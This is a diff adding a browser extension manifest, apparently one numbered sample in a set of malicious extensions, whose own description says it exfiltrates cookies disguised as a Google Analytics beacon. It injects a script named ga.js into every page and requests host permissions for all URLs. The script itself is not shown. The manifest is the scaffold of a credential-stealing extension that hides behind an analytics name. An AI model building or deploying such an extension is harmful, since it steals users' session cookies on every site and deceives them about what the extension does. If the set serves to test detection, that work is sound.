@@ -1,0 +1,14 @@
+{
+  "manifest_version": 3,
+  "name": "09-telegram-ga-exfil",
+  "version": "1.0",
+  "description": "Exfiltrates cookies disguised as a Google Analytics beacon",
+  "content_scripts": [
+    {
+      "matches": ["<all_urls>"],
+      "js": ["ga.js"],
+      "run_at": "document_idle"
+    }
+  ],
+  "host_permissions": ["<all_urls>"]
+}
